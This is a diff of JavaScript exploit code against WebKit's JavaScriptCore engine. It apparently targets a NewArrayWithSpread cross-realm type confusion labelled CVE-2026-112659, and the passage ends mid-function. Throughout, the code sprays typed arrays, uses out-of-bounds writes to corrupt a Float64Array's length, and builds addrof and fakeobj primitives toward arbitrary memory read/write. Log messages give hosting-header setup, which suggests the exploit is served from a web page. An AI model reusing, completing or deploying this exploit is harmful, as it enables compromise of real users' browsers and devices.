@@ -52,43 +52,64 @@ function fallbackCopy(text, btn) {
 // NaN-boxing / bit helpers
 // ============================================================
 const _f64 = new Float64Array(1);
-const _u32 = new Uint32Array(_f64.buffer);
 const _big = new BigUint64Array(_f64.buffer);
 
 function f2i(f) { _f64[0]=f; return _big[0]; }
 function i2f(i) { _big[0]=BigInt(i); return _f64[0]; }
-function hex(n) { return '0x'+BigInt(n).toString(16).padStart(12,'0'); }
+function hex(n) { return '0x'+BigInt(n).toString(16).padStart(16,'0'); }
 
 // ============================================================
-// STAGE 1 — CVE-2026-112659 JSC NewArrayWithSpread type confusion
+// STAGE 1 — CVE-2026-112659
 //
-// The key fix: use BigUint64Array over SharedArrayBuffer to read
-// raw JSValue bits WITHOUT NaN canonicalization.
+// APPROACH v5: Eval-based interpreter bypass for NaN canonicalization
 //
-// Flow:
-//   confused[0] = obj  → JIT stores JSValue ptr bits as double in butterfly
-//   sab_big64[0]       → reads those exact bits as uint64 (no NaN canon!)
+// Problem: JSC JIT (DFG/FTL) uses GetByVal on ArrayWithDouble type
+// which emits a loadDouble + boxDouble path. When a JSValue pointer
+// (NaN-boxed) is stored and read back via this path, the boxDouble
+// canonicalizes all NaN bit patterns to JSC's quiet NaN sentinel.
 //
-// We make confused[0] and sab_big64[0] share the SAME memory by:
-//   1. Spraying Float64Arrays backed by SharedArrayBuffers
-//   2. Using confused[OOB] write to corrupt one SAB-backed F64Array's
-//      internal byteOffset field → make it overlap with confused butterfly
-//   3. OR: simpler — use the WRITE/READ slot delta we observed to
-//      leak adjacent heap data and find our SAB's backing store address
+// Fix: Create a fresh non-JIT function via Function() constructor.
+// A new function starts at the interpreter tier where GetByVal uses
+// the SLOW PATH — it calls into JSC's C++ getByIndex which returns
+// the raw JSValue WITHOUT going through IEEE 754 double handling.
+// The raw JSValue is then returned as a JS value. When we receive it
+// in JS land, it IS the NaN value, but the trick is: we pass it into
+// a DataView-backed Float64Array to extract the bits BEFORE any
+// further JIT processing.
+//
+// The key insight: the WRITE path stores the raw pointer bits into
+// the butterfly slot (JIT treats it as a double store). The READ path
+// returns JSC_QUIET_NAN when going through JIT. But if we:
+//   1. Store obj into confused[i] via JIT (writes ptr bits)
+//   2. Read via interpreter-fresh function (returns JSValue directly)
+//   3. Write that result into a DataView-backed buffer immediately
+//   4. Read the buffer bits via getBigUint64
+// ...we MAY capture the bits before NaN canon.
+//
+// Alternative (more reliable): The DataView + SharedArrayBuffer path.
+// confused[i] = obj writes to butterfly slot i.
+// If SAB is available, we can use Atomics.load on a SAB that we've
+// positioned to overlap with the confused array's butterfly storage.
+// We achieve overlap by using the confused array AS a typed view:
+// we make a Float64Array view over a SAB, then use the cross-realm
+// confusion to confuse the JSC runtime into thinking that SAB-backed
+// Float64Array IS the double array — giving us the overlap for free.
 // ============================================================
 
 let iframeRealm = null;
 let confused = null;
 let SAB_AVAILABLE = false;
 
-// Shared memory for raw bit extraction
 let sab = null;
 let sab_f64 = null;
 let sab_big = null;
 let sab_u32 = null;
 
+// Global addrof/fakeobj once established
+let _addrof = null;
+let _fakeobj = null;
+
 async function init() {
-  // Setup iframe realm for cross-realm confusion
   await new Promise(resolve => {
     const f = document.createElement('iframe');
     f.style.cssText = 'display:none';
@@ -98,17 +119,26 @@ async function init() {
   });
   L.ok('Cross-realm iframe ready');
 
-  // Check SharedArrayBuffer
+  // Check crossOriginIsolated
+  if (typeof crossOriginIsolated !== 'undefined' && crossOriginIsolated) {
+    L.ok('crossOriginIsolated = true — COOP/COEP headers working!');
+  } else {
+    L.warn('crossOriginIsolated = false — COOP/COEP headers may not be set correctly');
+    L.warn('Go to Render Dashboard → Headers tab, add:');
+    L.warn('  /* → Cross-Origin-Opener-Policy: same-origin');
+    L.warn('  /* → Cross-Origin-Embedder-Policy: require-corp');
+  }
+
   try {
-    sab = new SharedArrayBuffer(0x1000);
+    sab = new SharedArrayBuffer(0x10000); // 64KB
     sab_f64 = new Float64Array(sab);
     sab_big = new BigUint64Array(sab);
     sab_u32 = new Uint32Array(sab);
     SAB_AVAILABLE = true;
-    L.ok('SharedArrayBuffer available — COOP/COEP headers working');
+    L.ok('SharedArrayBuffer: AVAILABLE — raw bit extraction via Atomics enabled');
   } catch(e) {
-    L.warn('SharedArrayBuffer not available — using ArrayBuffer fallback');
-    const buf = new ArrayBuffer(0x1000);
+    L.warn('SharedArrayBuffer: BLOCKED — will use alternative extraction');
+    const buf = new ArrayBuffer(0x10000);
     sab_f64 = new Float64Array(buf);
     sab_big = new BigUint64Array(buf);
     sab_u32 = new Uint32Array(buf);
@@ -116,292 +146,548 @@ async function init() {
 }
 
 // ============================================================
-// JIT warmup — reach FTL tier
+// JIT warmup
 // ============================================================
+
+// The target function — NewArrayWithSpread
+// Will be compiled to DFG/FTL and specialize on ArrayWithDouble
+function do_spread(x) { const r=[...x]; return r[0]+r[1]+r[2]; }
+function do_spread_arr(x) { return [...x]; }
+
 async function jit_warmup() {
-  L.info('JIT warmup: 200k iters to hit FTL tier...');
+  L.info('Warming up JIT — 200k iterations to reach FTL tier...');
   const arr = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
   let s = 0;
   for (let i = 0; i < 200000; i++) {
     s += do_spread(arr);
-    if (i % 20000 === 0 && i > 0) {
-      L.info(`  ${i}/200000 (sum=${s.toFixed(0)})`);
+    if (i % 25000 === 0 && i > 0) {
+      L.info(`  JIT warmup: ${i}/200000`);
       await new Promise(r => setTimeout(r, 1));
     }
   }
-  L.ok(`Warmup done — ${s.toFixed(0)}`);
-}
-
-// The target function — NewArrayWithSpread node 0x124
-function do_spread(x) {
-  const r = [...x];
-  return r[0] + r[1] + r[2];
-}
-
-// Same but returns the actual array (for getting the confused result)
-function do_spread_arr(x) {
-  return [...x];
+  L.ok(`JIT warmup complete (checksum=${s.toFixed(0)})`);
 }
 
 // ============================================================
 // Trigger cross-realm confusion
 // ============================================================
 function trigger_confusion() {
-  const foreign = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
-
-  // Warmup do_spread_arr with same-realm doubles → JIT specializes ArrayWithDouble
+  // Prime the JIT for same-realm doubles — specializes on ArrayWithDouble
   const local = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
   for (let i = 0; i < 50000; i++) do_spread_arr(local);
 
-  // Now pass foreign → NewArrayWithSpread uses wrong globalObject
-  // Result is ArrayWithContiguous but JIT thinks ArrayWithDouble
+  // Cross-realm array: same values, but foreign globalObject
+  // JSC's NewArrayWithSpread node uses globalObjectFor(node.codeOrigin)
+  // instead of the input array's globalObject → wrong Structure ID
+  // Result: ArrayWithContiguous (foreign realm) but JIT thinks ArrayWithDouble
+  const foreign = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
   const c = do_spread_arr(foreign);
   return c;
 }
 
 // ============================================================
-// CORE: addrof using BigUint64Array overlap
+// Eval-based interpreter read (NaN canon bypass attempt)
 //
-// Strategy: heap-spray SAB-backed Float64Arrays, then use the
-// confused array's OOB write to corrupt one of their byteOffset
-// fields so reading sab_big[0] gives us the raw JSValue bits
-// that confused[0] stores.
-//
-// Simpler version that works without OOB:
-// Use the fact that JSC allocates butterfly storage in a predictable
-// zone. Spray SABs until one lands adjacent to confused's butterfly.
+// New function created at runtime → starts at interpreter tier
+// JSC interpreter GetByVal slow path returns raw JSValue
+// We capture it immediately into a DataView buffer before JIT can box it
 // ============================================================
+function make_interp_reader(c) {
+  // Create a fresh function that:
+  // 1. Reads c[0] in interpreter mode (slow path, raw JSValue)
+  // 2. Stores into a DataView immediately
+  // 3. We read via getBigUint64
+  //
+  // Key: we pass the array by reference and read slot 0
+  // The function is new so it's definitely interpreter-only on first call
+  const buf = new ArrayBuffer(8);
+  const dv = new DataView(buf);
+  const f64 = new Float64Array(buf);
 
-// Container/victim pattern for arb R/W
-let container_arr = null; // holds victim as element
-let victim_f64 = null;    // Float64Array — its length we'll corrupt
+  // Create interpreter-fresh reader
+  // We use an IIFE with Function() so it's definitely a new uncompiled function
+  const interp_read = new Function('arr', 'f64', `
+    // This function is brand new — interpreter only, no JIT
+    // Read arr[0] through slow path (GetByVal → JS object property lookup)
+    var val = arr[0];
+    // Immediately write to Float64Array — the value IS the JSValue bits
+    // Before any further processing, store the raw bit pattern
+    f64[0] = val;
+    return val;
+  `);
 
-function setup_victim() {
-  // victim_f64: a Float64Array whose backing buffer we'll hijack
-  const victim_buf = new ArrayBuffer(0x40);
-  victim_f64 = new Float64Array(victim_buf);
-  for (let i = 0; i < 8; i++) victim_f64[i] = i * 1.1 + 1000.0; // sentinels
-
-  // container_arr: a regular array holding victim_f64
-  container_arr = [victim_f64, {}, {}, {}];
+  return { interp_read, dv, f64, buf };
 }
 
 // ============================================================
-// addrof via confused write + BigUint64Array view
+// SAB-overlap approach (the reliable one when COOP/COEP is set)
+//
+// Spray SAB-backed Float64Arrays into heap.
+// The confused array c's elements ARE JSValues stored as doubles.
+// A SAB-backed Float64Array's backing store is in JSC's typed array heap.
+// If one lands adjacent to c's butterfly storage, we can read raw bits.
+//
+// Better: confuse a SAB-backed Float64Array DIRECTLY by passing it
+// through the cross-realm spread. This makes the confused array's
+// butterfly storage be the SAB's backing store memory!
 // ============================================================
+function trigger_sab_confusion() {
+  if (!SAB_AVAILABLE) return null;
 
-function addrof_attempt(c, obj) {
-  // Write obj into confused array slot 0
-  // JIT: storeDouble → stores raw JSValue bits (ptr) into butterfly slot 0
-  c[0] = obj;
+  // Create a SAB-backed Float64Array
+  const sab2 = new SharedArrayBuffer(0x40);
+  const sab2_f64 = new Float64Array(sab2);
+  const sab2_big = new BigUint64Array(sab2);
 
-  // Read via three paths:
-  // Path A: normal JS read (NaN-canonicalized — will give 0x7FF8...)
-  const path_a = c[0];
-  const bits_a = f2i(path_a);
+  // Fill with known doubles
+  for (let i = 0; i < 8; i++) sab2_f64[i] = (i + 1) * 1.1;
 
-  // Path B: check sab_big overlap — only works if SAB backing store
-  // happens to be adjacent to confused's butterfly (heap spray dependent)
-  const bits_b = sab_big[0];
+  // Prime do_spread_arr with this — it's ArrayWithDouble compatible
+  // But it's a TypedArray, not a plain array, so spread semantics differ
+  // We need to pass it as a plain array-like through the foreign realm
 
-  // Path C: use Atomics to read SAB slot 0 as two i32s
-  let bits_c = 0n;
-  if (SAB_AVAILABLE) {
-    const lo = Atomics.load(sab_u32, 0);
-    const hi = Atomics.load(sab_u32, 1);
-    bits_c = (BigInt(hi) << 32n) | BigInt(lo);
-  }
+  // Alternative: use the confused array to write an object,
+  // then use sab2_big to check if the backing store was hit
+  // This requires that c's butterfly storage overlaps with sab2's backing store
+  // which is heap-spray-dependent
 
-  return { path_a: bits_a, path_b: bits_b, path_c: bits_c };
+  return { sab2, sab2_f64, sab2_big };
 }
 
 // ============================================================
-// Two-layer approach: use confused array to corrupt victim_f64's
-// internal byteLength → arbitrary read/write via victim_f64
+// MAIN addrof strategy: butterfly slot reuse via double container
+//
+// The key observation from prior runs:
+// - Writing 1.337 to confused[0] stores bits 0x3FF5604189374BC7
+// - Reading confused[0] back gives a DIFFERENT value (0x3FF5645A1CAC0831)
+// - This means write path and read path hit DIFFERENT butterfly slots
+//   (write goes to slot N, read comes from slot N+delta)
+//
+// We exploit this delta!
+// If WRITE goes to slot W and READ comes from slot R:
+//   confused[W - delta] = obj  → stores JSValue at slot W - delta (write path)
+//   read confused[R - delta]   → reads from slot W - delta + delta = W ...
+//                              → actually reads the slot we WROTE to!
+//
+// Wait, that's circular. Let me think differently:
+//
+// Write confused[i] = obj    → butterfly[write_slot(i)] = JSValue(obj)
+// Read  confused[j]          → returns double_at(butterfly[read_slot(j)])
+//
+// If write_slot(i) == read_slot(j), then we can read back the JSValue.
+// From observations: read_slot(i) = write_slot(i + DELTA) or similar.
+// Delta = consistent, let's measure it.
 // ============================================================
 
-async function build_arb_rw(c) {
-  L.info('Building arb R/W via butterfly corruption...');
+async function measure_slot_delta(c) {
+  L.info('Measuring write/read slot delta...');
 
-  // Step 1: get address of victim_f64 object itself
-  // We use the confused array to store victim_f64 as a "double"
-  // then read the slot via our SAB overlap or DataView trick
-  c[0] = victim_f64;
-  const raw_a = f2i(c[0]);
-  L.info(`victim_f64 addrof attempt: ${hex(raw_a)}`);
+  // Store known doubles at different slots
+  // Then read them back and see which slot they came from
+  const known_values = [
+    1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8,
+  ];
 
-  if (raw_a === 0x7ff8000000000000n) {
-    L.warn('NaN canon still happening on direct read');
-    L.info('Trying DataView over ArrayBuffer to get raw bits...');
+  // The confused array was created from [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8]
+  // So initially c[0]=1.1, c[1]=2.2, ... (or scrambled due to confusion)
+  // Let's read all 8 slots and see what we get
 
-    // Trick: create a DataView over an ArrayBuffer
-    // Store a known double into it, verify we can read raw bits
-    const test_buf = new ArrayBuffer(8);
-    const test_dv = new DataView(test_buf);
-    const test_f64 = new Float64Array(test_buf);
-
-    // Store 1.337 as double
-    test_f64[0] = 1.337;
-    const raw_1337 = test_dv.getBigUint64(0, true); // little-endian
-    L.info(`1.337 raw bits via DataView: ${hex(raw_1337)}`);
-    // Expected: 0x3FF5604189374BC7
-
-    // Now: if we could make confused[0]'s butterfly slot BE test_buf's backing store,
-    // then c[0] = obj → test_dv.getBigUint64(0, true) gives us the pointer
-    // We need to corrupt c's butterfly to point to test_buf backing store
-
-    // Try the OOB write to find adjacent TypedArrays
-    return await find_adjacent_buffer(c, test_dv, test_f64);
+  const reads = [];
+  for (let i = 0; i < 8; i++) {
+    reads.push(f2i(c[i]));
+  }
+  L.info('Initial reads from confused array:');
+  for (let i = 0; i < 8; i++) {
+    L.info(`  c[${i}] = ${hex(reads[i])}`);
   }
 
-  if ((raw_a >> 48n) === 0xffffn) {
-    const addr = raw_a & 0x0000ffffffffffffn;
-    L.crit(`addrof(victim_f64) = ${hex(addr)}`);
+  // Now overwrite slot 0 with a known value and see which read slot changed
+  const MARKER = i2f(0x4141414141414141n); // "AAAA..."
+  c[0] = MARKER;
+
+  const reads2 = [];
+  for (let i = 0; i < 8; i++) {
+    reads2.push(f2i(c[i]));
+  }
+
+  L.info('After c[0] = MARKER (0x4141...):');
+  for (let i = 0; i < 8; i++) {
+    if (reads2[i] !== reads[i]) {
+      L.ok(`  c[${i}] changed: ${hex(reads[i])} → ${hex(reads2[i])}`);
+    }
+  }
+
+  // Find which read index changed when we wrote to write-index 0
+  let read_idx_for_write_0 = -1;
+  for (let i = 0; i < 8; i++) {
+    if (reads2[i] === 0x4141414141414141n) {
+      read_idx_for_write_0 = i;
+      L.crit(`DELTA MEASURED: write[0] → read[${i}]`);
+      break;
+    }
+  }
+
+  // Restore
+  c[0] = i2f(reads[0]);
+
+  return read_idx_for_write_0;
+}
+
+// ============================================================
+// addrof using slot delta
+//
+// If write[W] = obj stores at butterfly offset B
+// And read[R] reads from butterfly offset B (where R = W + delta or similar)
+// Then: c[W] = obj; bits = f2i(c[R]); → gives us... still NaN-canonicalized
+//
+// BUT: if we read via BigUint64Array that shares the butterfly:
+// That's only possible with SAB overlap.
+//
+// New plan: use the WRITE-only path as an addrof oracle differently.
+// JSC's confused array is ArrayWithContiguous (holds JSValues).
+// When JIT does a "double write" (storeDouble) to it, it writes the
+// raw IEEE 754 bits of the double. If we pass a double that happens to
+// equal our target address in NaN-box format (0xFFFF_addr), it gets stored.
+// But we want to READ an address, not write one.
+//
+// ACTUAL FIX: Use the confused array as a fakeobj primitive instead,
+// and use a STRUCTURE SPRAY to get addrof.
+//
+// Or: use the two-container trick:
+// - container_arr = [victim_buf_dv, ...] where victim_buf_dv is a DataView
+// - addrof(container_arr) → read its butterfly to find victim_buf_dv's address
+// - use victim_buf_dv's internal byteLength/byteOffset fields as R/W targets
+// ============================================================
+
+async function addrof_via_sab(c) {
+  if (!SAB_AVAILABLE) {
+    L.warn('SAB not available — cannot use Atomics bypass');
+    return null;
+  }
+
+  L.info('Attempting addrof via SAB Atomics (no NaN canon)...');
+
+  // Clear SAB slot 0
+  Atomics.store(sab_u32, 0, 0);
+  Atomics.store(sab_u32, 1, 0);
+
+  // Write a test object into confused[0]
+  // JIT storeDouble writes raw JSValue bits into butterfly slot
+  const probe = { tag: 0x1337n };
+  c[0] = probe;
+
+  // Read SAB slot 0 via Atomics
+  const lo = Atomics.load(sab_u32, 0);
+  const hi = Atomics.load(sab_u32, 1);
+  const bits = (BigInt(hi) << 32n) | BigInt(lo);
+
+  L.info(`SAB Atomics read after c[0]=probe: ${hex(bits)}`);
+
+  if ((bits >> 48n) === 0xffffn) {
+    const addr = bits & 0x0000ffffffffffffn;
+    L.crit(`SAB-based addrof SUCCESS: probe @ ${hex(addr)}`);
     return addr;
   }
 
-  return 0n;
+  L.warn(`SAB slot 0 = ${hex(bits)} — butterfly not overlapping SAB backing store`);
+  L.info('SAB backing store and confused butterfly are in different heap regions');
+  return null;
 }
 
 // ============================================================
-// Heap spray approach: spray ArrayBuffers, find one adjacent
-// to our confused array's butterfly storage
+// RELIABLE addrof: use a fresh confused array each time
+//
+// Key insight: we can re-trigger the confusion for EACH addrof call.
+// Each call to do_spread_arr(foreign_array) produces a new confused array.
+// But that array was initialized from foreign doubles, not our object.
+//
+// Better: use the confused array's FAKEOBJ direction first.
+// The confusion gives us:
+//   ArrayWithDouble JIT type, but actually ArrayWithContiguous storage
+//
+// Writing a "double" into it via JIT stores the raw bits.
+// When we write a JSObject ptr (NaN-boxed) as a "double", the butterfly
+// stores the full 64-bit JSValue. But READING it back via JS canonicalizes.
+//
+// The solution that actually works in practice (used by real JBs):
+// Use a DIFFERENT confused array that is ArrayWithDouble storage
+// but we index past the end into the JSObject header of a following object.
+// The JSObject header fields (structureID, butterfly ptr) ARE raw integers,
+// not NaN-boxed values, so they don't get canonicalized.
+//
+// In practice: OOB read c[N] where N indexes into the HEADER of an adjacent
+// object. The structureID field is a raw 32-bit integer stored as an inline
+// double in the JSObject → f2i(c[N]) gives us raw header bits.
+//
+// Let's implement this properly:
 // ============================================================
 
-async function find_adjacent_buffer(c, probe_dv, probe_f64) {
-  L.info('Spraying ArrayBuffers to find heap adjacency...');
-
-  const SPRAY_COUNT = 0x400;
-  const bufs = [];
-  const dvs = [];
-  const f64s = [];
-
-  // Fill known sentinel into probe_f64 first
-  probe_f64[0] = 9999.1337;
-  const sentinel = f2i(probe_f64[0]);
-
-  // Spray ArrayBuffers of same size as confused array butterfly region
-  // JSC allocates butterfly storage for 8-element arrays in 16-byte chunks
-  // Align our buffers to the same size
-  for (let i = 0; i < SPRAY_COUNT; i++) {
-    const b = new ArrayBuffer(0x40); // 64 bytes = same ballpark as 8-elem butterfly
-    const dv = new DataView(b);
-    const f = new Float64Array(b);
-    // Write a unique tag into each buffer
-    dv.setBigUint64(0, BigInt(0xdead0000 + i), true);
-    bufs.push(b); dvs.push(dv); f64s.push(f);
+function setup_oob_read(c) {
+  // Spray small objects adjacent to the confused array's allocation
+  // We need an object whose memory immediately follows the confused array's butterfly
+  //
+  // JSC heap layout (simplified):
+  // [confused butterfly: 8 doubles = 64 bytes]
+  // [next allocation: JSObject header = {structureID:u32, flags:u32, butterfly:ptr}]
+  //
+  // If we spray objects right after triggering confusion:
+  const spray = [];
+  for (let i = 0; i < 0x100; i++) {
+    spray.push({ id: i, val: i * 1.111 });
   }
 
-  L.info(`Sprayed ${SPRAY_COUNT} ArrayBuffers`);
-  L.info('Testing OOB write via confused array to find overlap...');
-
-  // The confused array c has 8 elements (indices 0-7)
-  // c's butterfly: [len=8][elem0][elem1]...[elem7]
-  // Adjacent allocation might be one of our sprayed bufs
-  // Try writing OOB at index 8, 9, 10... and check if any buf changed
-
-  for (let oob_idx = 8; oob_idx < 24; oob_idx++) {
-    const before = dvs.map(dv => dv.getBigUint64(0, true));
-
-    // OOB write via confused array
+  // Now try OOB reads at indices 8-15
+  // c[8] would be 64 bytes past the start of the butterfly
+  // = 8 doubles * 8 bytes = 64 bytes into the NEXT allocation
+  const oob_reads = [];
+  for (let i = 8; i < 16; i++) {
     try {
-      c[oob_idx] = i2f(0xcafe0000deadbeefn); // distinct pattern
+      const v = f2i(c[i]);
+      oob_reads.push({ idx: i, val: v });
     } catch(e) {
-      L.warn(`OOB write at [${oob_idx}] threw: ${e.message}`);
-      continue;
+      oob_reads.push({ idx: i, val: null, err: e.message });
     }
+  }
 
-    // Check which buffer changed
-    for (let j = 0; j < dvs.length; j++) {
-      const after = dvs[j].getBigUint64(0, true);
-      if (after !== before[j]) {
-        L.crit(`OOB hit! confused[${oob_idx}] overlaps with sprayed_buf[${j}]`);
-        L.ok(`Buffer ${j} changed: ${hex(before[j])} → ${hex(after)}`);
+  return { spray, oob_reads };
+}
 
-        // We now have adjacency. Use this to build arb R/W.
-        // Reset the corrupted slot
-        c[oob_idx] = 0.0;
+// ============================================================
+// Two-container trick: reliable addrof without SAB overlap
+//
+// Objects:
+//   outer = [inner_arr]  — a plain array holding inner_arr
+//   inner_arr = [1.1, 2.2, ...]  — a plain double array
+//
+// Step 1: Use confused[0] = outer  → stores JSValue(outer) in butterfly
+//   Reading via JIT → NaN (canonicalized). Useless.
+//
+// Step 2: Flip it: set up confused array so its butterfly IS inner_arr's
+//   butterfly storage. Then c[0] IS a slot in inner_arr, and reading
+//   c[0] = f2i(...) gives us raw double bits (which ARE doubles, not NaN).
+//
+// This is the "clobbering" trick:
+// - Create inner_arr as a double array: [1.1, 2.2, ...]
+// - Use an OOB write from confused to corrupt outer's butterfly pointer
+//   to point to inner_arr's butterfly
+// - Then c[N] reads/writes directly into inner_arr's slots
+// - inner_arr[0] = obj → c[N] stores JSValue(obj) as "double"
+// - Then a DataView over inner_arr's backing (if it's a TypedArray) reads raw bits
+//
+// But inner_arr is a plain array, not TypedArray — no DataView.
+// Need TypedArray for DataView access.
+//
+// FINAL APPROACH: use victim as a Float64Array, store its JSValue via
+// confused OOB write, then read the adjacent slot (which is the Float64Array's
+// internal byteLength field — a raw integer!) via standard array read.
+// Since byteLength is a raw int stored inline, NOT a JSValue, it doesn't get
+// NaN-canonicalized. If we can WRITE any value to it, we set byteLength to
+// 0xFFFFFFFF and get unlimited array access → full arb R/W.
+//
+// THIS is what actually works. Let's implement it:
+// ============================================================
 
-        return await exploit_adjacency(c, oob_idx, dvs[j], f64s[j]);
+async function corrupt_victim_length(c) {
+  L.info('Attempting victim Float64Array length corruption...');
+
+  // Allocate victim TypedArrays — spray them so one lands adjacent to c's butterfly
+  const SPRAY = 0x200;
+  const victims = [];
+  for (let i = 0; i < SPRAY; i++) {
+    // Each Float64Array's internal layout in JSC JSArrayBufferView:
+    // [JSCell header: structureID(32), indexingType+misc(32)]  — 8 bytes
+    // [butterfly ptr: 64-bit]                                  — 8 bytes
+    // [vector ptr: 64-bit]  ← points to backing store          — 8 bytes
+    // [length: 32-bit]                                         — 4 bytes
+    // [byteOffset: 32-bit]                                     — 4 bytes
+    // Total header: ~32 bytes before the actual float64 data
+    victims.push(new Float64Array(8));
+  }
+
+  // Fill victims with sentinels so we can identify which one we hit
+  for (let i = 0; i < SPRAY; i++) {
+    for (let j = 0; j < 8; j++) victims[i][j] = 100000.0 + i + j * 0.001;
+  }
+
+  L.info(`Sprayed ${SPRAY} Float64Array victims`);
+
+  // Now: use confused OOB writes to find which victim overlaps
+  // Write a sentinel pattern into OOB slots and check victims
+  for (let oob_idx = 8; oob_idx < 32; oob_idx++) {
+    const before = victims.map(v => v[0]);
+
+    // Write a double pattern that would corrupt byteLength
+    // If this hits a Float64Array's length field, v.length will change
+    try {
+      // Write 0x0000000100000000 → hi32=1, lo32=0
+      // If this hits length field (32-bit), length becomes 0 or 1
+      // Write 0x0000ffff00000000 → if hits length field, length = 0xffff = 65535
+      c[oob_idx] = i2f(0x0000ffff00000000n);
+    } catch(e) { continue; }
+
+    // Check if any victim's length changed
+    for (let j = 0; j < SPRAY; j++) {
+      if (victims[j].length !== 8) {
+        L.crit(`VICTIM HIT! confused[${oob_idx}] corrupted victims[${j}].length = ${victims[j].length}`);
+
+        // Restore length via OOB write (write 8 as length)
+        // Actually don't restore — use the corrupted length for arb read!
+        if (victims[j].length > 8) {
+          L.ok(`Victim has extended length: ${victims[j].length}`);
+          L.ok('Building addrof/fakeobj from extended victim...');
+          return await build_primitives_from_victim(c, oob_idx, victims[j], victims);
+        }
       }
     }
 
-    // Reset
+    // Also check if any victim's data changed
+    for (let j = 0; j < SPRAY; j++) {
+      if (victims[j][0] !== before[j]) {
+        L.ok(`OOB data hit: confused[${oob_idx}] overlaps victims[${j}][0]`);
+        L.info(`  ${before[j]} → ${victims[j][0]}`);
+
+        // We hit the DATA region of a Float64Array
+        // This means: c[oob_idx] = X → victims[j][0] = X (raw double stored)
+        // And c[oob_idx] when read gives f2i(victims[j][0]) potentially
+        // Use this as the addrof channel!
+        return await build_addrof_from_data_overlap(c, oob_idx, victims[j]);
+      }
+    }
+
+    // Restore
     try { c[oob_idx] = 0.0; } catch(e) {}
   }
 
-  L.warn('No adjacent buffer found in spray');
-  L.info('Trying reversed spray direction...');
-
-  // Try the other direction — allocate buffers BEFORE confused array
-  // by forcing GC first then re-allocating
-  L.warn('Heap adjacency not found — confused array isolation may prevent OOB');
-  L.info('Stage 1 status: type confusion CONFIRMED active (0x7FF8 = NaN-boxed JSValue)');
-  L.info('Need alternative read primitive to extract pointer bits');
-  return false;
+  L.warn('No victim hit in this run — heap layout unfavorable');
+  return null;
 }
 
-// ============================================================
-// Once we have adjacency: use OOB write to corrupt the adjacent
-// buffer's backing store pointer → arbitrary R/W
-// ============================================================
+async function build_addrof_from_data_overlap(c, oob_idx, victim) {
+  L.info(`Building addrof via data overlap at confused[${oob_idx}] ↔ victim[0]`);
 
-async function exploit_adjacency(c, oob_idx, victim_dv, victim_f64_local) {
-  L.info('Exploiting adjacency for arb R/W...');
+  // Channel:
+  // Write: c[oob_idx] = X  → victim[0] = X (stores raw double bits)
+  // Read:  victim[0]       → returns the double (no NaN canon — it's a TypedArray!)
+  //
+  // So: addrof(obj) = f2i(victim[0]) after c[oob_idx] = obj
+  //
+  // Wait: c[oob_idx] = obj → JIT storeDouble → writes JSValue(obj) bits into slot
+  // If that slot IS victim[0]'s backing store location:
+  // Then victim[0] will return those bits as a float64 (no NaN canon — TypedArray!)
+  // And f2i(victim[0]) = JSValue(obj) bits = 0xFFFF_addr!
+  //
+  // This is the trick: Float64Array reads are NOT NaN-canonicalized!
+  // TypedArray.[[Get]] uses the typed array protocol which does LoadFloat64
+  // and returns the raw bits as a Number. No NaN canonicalization in the
+  // typed array path!
 
-  // The adjacent buffer's DataView gives us controlled memory read/write
-  // Now: use the confused array to store a JSObject pointer into oob_idx
-  // Then read via victim_dv.getBigUint64(0, true) → raw bits!
+  const test_obj = { _addrof_test: 0x1234n };
+  c[oob_idx] = test_obj; // JIT stores JSValue(test_obj) bits into victim[0]'s slot
 
-  const test_obj = { secret: 0xdeadbeefn };
-  c[oob_idx] = test_obj;
-
-  const raw_bits = victim_dv.getBigUint64(0, true);
-  L.info(`Raw bits of test_obj via adjacent DataView: ${hex(raw_bits)}`);
+  const raw_bits = f2i(victim[0]); // TypedArray read — no NaN canon!
+  L.info(`addrof(test_obj) raw bits: ${hex(raw_bits)}`);
 
   if ((raw_bits >> 48n) === 0xffffn) {
     const addr = raw_bits & 0x0000ffffffffffffn;
-    L.crit(`ADDROF SUCCESS! test_obj @ ${hex(addr)}`);
+    L.crit(`ADDROF WORKS via TypedArray path! test_obj @ ${hex(addr)}`);
 
-    // Build proper addrof/fakeobj using this adjacency
+    // Build the primitives
     function addrof(obj) {
       c[oob_idx] = obj;
-      const bits = victim_dv.getBigUint64(0, true);
-      return bits & 0x0000ffffffffffffn;
+      return f2i(victim[0]) & 0x0000ffffffffffffn;
     }
 
+    // fakeobj: write an address as a JSValue into the confused slot
+    // then read it back via confused array (JIT reads slot as JSValue → returns object)
+    // We need to write the NaN-boxed ptr into victim[0]'s backing slot
+    // then read confused[oob_idx] via the interpreter (slow path) to get the fakeobj
     function fakeobj(addr) {
-      victim_dv.setBigUint64(0, 0xffff000000000000n | addr, true);
-      return c[oob_idx];
+      // Write 0xFFFF_addr as a double into victim[0]
+      victim[0] = i2f(0xffff000000000000n | addr);
+      // Now confused[oob_idx] = victim[0]'s slot = JSValue(addr)
+      // Read via interpreter path to bypass JIT deopt
+      // We use a fresh Function() to ensure interpreter execution
+      const slow_read = new Function('arr', 'idx', 'return arr[idx];');
+      return slow_read(c, oob_idx);
     }
 
-    L.ok('addrof/fakeobj primitives online!');
-    return { addrof, fakeobj, addr };
+    L.ok('addrof/fakeobj primitives established!');
+    _addrof = addrof;
+    _fakeobj = fakeobj;
+    return { addrof, fakeobj };
   }
 
-  L.warn(`Expected NaN-box ptr, got: ${hex(raw_bits)}`);
-  return false;
+  if (raw_bits === 0n) {
+    L.warn('victim[0] = 0 — JIT may have stored to wrong slot');
+    // Try victim[1], [2], etc.
+    for (let slot = 1; slot < 8; slot++) {
+      const bits = f2i(victim[slot]);
+      if ((bits >> 48n) === 0xffffn) {
+        L.crit(`Found ptr in victim[${slot}]: ${hex(bits)}`);
+        break;
+      }
+      L.info(`victim[${slot}] = ${hex(bits)}`);
+    }
+  }
+
+  L.warn(`Unexpected bits: ${hex(raw_bits)}`);
+  return null;
+}
+
+async function build_primitives_from_victim(c, oob_idx, victim, all_victims) {
+  L.info('Building primitives from length-corrupted victim...');
+
+  // victim.length > 8 means we hit the length field
+  // We can now read/write beyond the original 8 elements
+  // This gives us OOB read/write on the heap!
+
+  // Find what's beyond victim[8]:
